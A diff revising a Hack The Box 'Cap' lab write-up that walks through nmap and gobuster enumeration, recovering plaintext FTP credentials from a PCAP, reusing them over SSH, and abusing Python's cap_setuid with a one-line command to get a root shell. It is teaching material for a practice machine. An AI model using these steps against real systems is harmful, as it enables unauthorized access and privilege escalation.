@@ -1,69 +1,64 @@
-# HackTheBox-Cap Writeup | PCAP & SUID
+# HackTheBox - Cap | PCAP Analysis & Linux Privilege Escalation
 
+## Machine Overview
 
+**Cap** is an Easy-level Linux machine on Hack The Box. The challenge focuses on web enumeration, network traffic inspection, credential discovery, and Linux privilege escalation.
 
-## Synopsis
+The machine hosts a web-based security monitoring dashboard that provides access to captured network traffic. By inspecting one of the available PCAP files in Wireshark, we can recover credentials transmitted without encryption.
 
-"Cap" is an Easy-difficulty HackTheBox machine featuring a Gunicorn web server running a security dashboard. The dashboard provides access to PCAP files for network traffic analysis. One of these PCAP files contains credentials transmitted in clear text, which can be used to access the FTP service.
+Those credentials provide access to the machine through SSH. After gaining a foothold as `nathan`, further enumeration reveals an interesting Linux capability assigned to Python. Abusing this capability allows us to escalate privileges and obtain root access.
 
-Due to password reuse, the same credentials allow SSH access as the user `nathan`. During privilege escalation, we discover that Python has the `cap_setuid` capability enabled, which allows us to obtain a root shell.
-
-## Skills Required
-
-- Web Enumeration
-- PCAP Analysis
-- Linux Enumeration
-
-## Skills Learned
-
-- Analyzing Network Traffic Using Wireshark
-- Discovering Credentials in PCAP Files
-- Linux Capabilities Abuse (`cap_setuid`)
+**Topics covered:**
+- Web Application Enumeration
+- Nmap Scanning
+- PCAP Investigation with Wireshark
+- Credential Extraction
+- Linux Capabilities
 - Privilege Escalation
 
-## Enumeration
+---
 
-First, let's perform a full-port scan to identify the running services.
+## 1. Reconnaissance & Port Scanning
+
+I started by checking all TCP ports to identify the services exposed by the target.
 
 ```bash
 iamwhoiam@iamwhoiam:~$ nmap -p- -sV -sC -v -oA enum --min-rate 4500 --max-rtt-timeout 1500ms --open TARGET_IP
 ```
 
-**Nmap Results:**
+The scan identified three accessible services:
 
-```text
-PORT   STATE SERVICE VERSION
-21/tcp open  ftp     vsftpd 3.0.3
-22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.2
-80/tcp open  http    gunicorn
-```
+| Port | Service | Version |
+|---|---|---|
+| 21 | FTP | vsftpd 3.0.3 |
+| 22 | SSH | OpenSSH 8.2p1 |
+| 80 | HTTP | Gunicorn |
 
-Nmap reveals three open ports: FTP (21), SSH (22), and HTTP (80).
+The HTTP service looked interesting, so I decided to investigate the web application before attempting to access the other services.
 
-Let's access the HTTP service through a browser.
+## 2. Web Application Enumeration
 
-
-
-The website displays a security dashboard containing security events, failed login attempts, and port scan information.
-
-On the left panel, we can find options such as Network Status, IP Config, and PCAP for analyzing network traffic.
-
-Let's explore the PCAP section.
-
-
-The dashboard displays captured packet information. We can download the PCAP files and analyze them using Wireshark.
+Opening the target's web service in a browser reveals a security monitoring dashboard.
 
 
 
-The PCAP file contains network traffic exchanged between the attacker machine and the target.
+The application provides information about network activity, including failed authentication attempts and suspicious connections.
 
-Let's perform directory enumeration on the `/data/` directory to discover available PCAP files.
+While exploring the navigation panel, I noticed an option for viewing captured network traffic. This appeared to be a promising place to investigate for potentially exposed information.
+
+
+
+The dashboard displays packet capture information that can be downloaded and examined locally.
+
+## 3. Discovering PCAP Files
+
+To identify the available resources under the `/data/` endpoint, I used Gobuster.
 
 ```bash
 iamwhoiam@iamwhoiam:~$ gobuster dir -u http://TARGET_IP/data/ -t 30 -w /usr/share/wordlists/dirb/common.txt -b 302,403,404
 ```
 
-**Gobuster Results:**
+**Interesting results:**
 
 ```text
 /0    (Status: 200)
@@ -76,50 +71,62 @@ iamwhoiam@iamwhoiam:~$ gobuster dir -u http://TARGET_IP/data/ -t 30 -w /usr/shar
 /3    (Status: 200)
 ```
 
-We discovered multiple files inside the `/data/` directory.
+These results indicate that multiple resources are accessible through the `/data/` endpoint.
 
-Let's access the first PCAP file.
+I decided to download one of the available captures and inspect its contents using Wireshark.
 
-## Initial Access
-
-
-
-Download the PCAP file and open it using Wireshark.
+## 4. PCAP Analysis & Credential Discovery
 
 
 
-After analyzing the captured packets, we discover FTP credentials transmitted in clear text.
+After downloading the capture file, I opened it in Wireshark to examine the communication between the systems.
 
-**Credentials discovered:**
 
-- Username: `nathan`
-- Password: `Buck3tH4TF0RM3!`
 
-Since password reuse is common, let's try these credentials to access the SSH service.
+During packet inspection, I found FTP authentication information transmitted in plaintext.
+
+**Recovered credentials:**
+
+| Field | Value |
+|---|---|
+| Username | `nathan` |
+| Password | `Buck3tH4TF0RM3!` |
+
+This is an important finding because the same credentials may have been reused for another service.
+
+Since SSH is also available, I tried authenticating with the recovered username and password.
+
+## 5. Initial Access - SSH
 
 ```bash
 iamwhoiam@iamwhoiam:~$ ssh nathan@TARGET_IP
 ```
 
-After successfully logging in, let's check the current user and retrieve the user flag.
+The login was successful. I now had access to the target as `nathan`.
+
+First, I verified the current account:
 
 ```bash
 nathan@cap:~$ id
 uid=1001(nathan) gid=1001(nathan) groups=1001(nathan)
+```
 
+Next, I retrieved the user flag:
+
+```bash
 nathan@cap:~$ cat user.txt
 
 ```
 
-We have successfully obtained the user flag.
+<badge color="success">User flag obtained</badge>
 
-## Privilege Escalation
+## 6. Privilege Escalation - Linux Capabilities
 
-Now let's enumerate the machine to identify possible privilege escalation vectors.
+With initial access established, the next objective was to identify a way to gain elevated privileges.
 
-We can use LinPEAS to identify interesting configurations, permissions, and Linux capabilities.
+I used LinPEAS to inspect the system for potentially exploitable configurations.
 
-The LinPEAS output reveals the following:
+One particularly interesting result was:
 
 ```text
 Files with capabilities (limited to 50):
@@ -127,21 +134,27 @@ Files with capabilities (limited to 50):
 /usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
 ```
 
-We discovered that the Python 3.8 binary has the `cap_setuid` capability enabled.
+The Python 3.8 executable has the `cap_setuid` capability assigned to it.
 
-The `cap_setuid` capability allows a process to change its user ID. Since Python has this capability, we can abuse it to change our UID to 0 (root).
+Normally, changing a process's UID to root requires sufficient privileges. However, this capability allows the Python process to change its user ID.
 
-Reference: https://gtfobins.github.io/gtfobins/python/#capabilities
+This provides a possible privilege escalation path.
 
-Let's execute the following command:
+I checked the Python capabilities technique documented on GTFOBins:
+
+https://gtfobins.github.io/gtfobins/python/#capabilities
+
+### Exploiting cap_setuid
+
+I executed the following command to change the process UID to `0` and spawn a Bash shell:
 
 ```bash
 nathan@cap:~$ /usr/bin/python3.8 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 ```
 
-We have successfully obtained a root shell!
+The command successfully spawned a shell with root privileges.
 
-Let's verify our privileges.
+To confirm the privilege level:
 
 ```bash
 root@cap:~# whoami && id
@@ -149,27 +162,44 @@ root
 uid=0(root) gid=1001(nathan) groups=1001(nathan)
 ```
 
-Finally, let's retrieve the root flag.
+The UID is now `0`, confirming that the privilege escalation worked. The primary group remains `nathan`, which does not prevent us from accessing the root-owned files in this scenario.
+
+Finally, I retrieved the root flag:
 
 ```bash
 root@cap:~# cat /root/root.txt
-
 ```
 
-## Conclusion
+<badge color="success">Root flag obtained</badge>
 
-In this machine, we learned how to:
+---
 
-- Enumerate open ports and services using Nmap.
-- Explore a web-based security dashboard.
-- Discover sensitive credentials by analyzing PCAP files in Wireshark.
-- Exploit password reuse to gain SSH access.
-- Enumerate Linux capabilities using LinPEAS.
-- Abuse Python's `cap_setuid` capability to obtain root privileges.
+## 7. Final Summary
 
-**Machine: Cap**
+The Cap machine demonstrated how seemingly harmless network monitoring data can expose sensitive authentication information.
 
-**Difficulty: Easy**
+The attack path was:
 
-**Techniques: PCAP Analysis | Credential Discovery | Linux Capabilities | Privilege Escalation**
+1. Identified FTP, SSH, and HTTP services using Nmap.
+2. Explored the Gunicorn security dashboard.
+3. Enumerated the `/data/` endpoint using Gobuster.
+4. Downloaded and inspected a PCAP file with Wireshark.
+5. Recovered FTP credentials from unencrypted network traffic.
+6. Reused the credentials to obtain SSH access as `nathan`.
+7. Identified the `cap_setuid` capability on Python using LinPEAS.
+8. Abused the capability to obtain root privileges.
 
+**Key Takeaways**
+
+- Unencrypted protocols can expose sensitive credentials.
+- Password reuse can turn a single credential leak into broader system access.
+- Linux capabilities should be configured carefully.
+- A binary with `cap_setuid` can potentially provide a privilege escalation opportunity.
+
+**Machine:** Cap  
+**Platform:** Hack The Box  
+**Difficulty:** Easy  
+**Operating System:** Linux  
+**Initial User:** nathan  
+**Final Privilege:** root  
+**Main Vulnerability:** Exposed credentials and misconfigured Linux capabilities
